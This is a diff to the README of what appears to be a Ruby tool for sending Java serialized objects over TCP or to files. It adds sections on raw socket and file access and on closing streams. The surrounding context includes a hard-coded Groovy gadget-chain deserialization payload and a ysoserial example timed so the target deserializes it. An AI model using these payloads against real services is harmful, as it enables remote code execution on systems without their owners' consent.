@@ -159,6 +159,37 @@ pwnStream.write_object(payload_path: "/file/to/be/used/with/write_object")
 ```ruby
 pwnStream.write_object(payload: "\xAC\xED\u0000\u0005sr\u00002sun.reflect.annotation.AnnotationInvocationHandlerU\xCA\xF5\u000F\u0015\xCB~\xA5\u0002\u0000\u0002L\u0000\fmemberValuest\u0000\u000FLjava/util/Map;L\u0000\u0004typet\u0000\u0011Ljava/lang/Class;xps}\u0000\u0000\u0000\u0001\u0000\rjava.util.Mapxr\u0000\u0017java.lang.reflect.Proxy\xE1'\xDA\xCC\u0010C\xCB\u0002\u0000\u0001L\u0000\u0001ht\u0000%Ljava/lang/reflect/InvocationHandler;xpsr\u0000,org.codehaus.groovy.runtime.ConvertedClosure\u0010#7\u0019\xF7\u0015\xDD\e\u0002\u0000\u0001L\u0000\nmethodNamet\u0000\u0012Ljava/lang/String;xr\u0000-org.codehaus.groovy.runtime.ConversionHandler\u0010#7")
 ```
+# Custom writing and reading
+you can access the underlaying TCP socket and file using `PwnStream#outstream` and `PwnStream#instream`.
+
+in case of TCP mode both `outstream` and `instream` are the same and point to a `TCPSocket` object, in case of file mode `outstream` is a a write only stream to the file, and `instream` is a stream with read only access to the file.
+```Ruby
+# TCP mode
+socket = pwnStream.instream # or pwnStream.outstream
+socket.write("\xFF")
+=> 1
+socket.getbyte
+=> 255
+
+# File mode
+pwnStream.outstream.putc("A")
+=> "A"
+pwnStream.instream.getc
+=> "A"
+```
+
+# close!
+use `PwnStream#close!` method to close the underlying socket or file handles. in TCP mode this is not recommended as usually the socket get closed before the deserialization process takes place.
+```ruby
+# TCP mode
+pwnStream.write_object(ysoserial: true)
+sleep 1 # without a sleep() call the socket will get closed before deserialization.
+pwnStream.close!
+
+# File mode
+pwnStream.write_utf("AA")
+pwnStream.close!
+```
 
 # List of methods
 
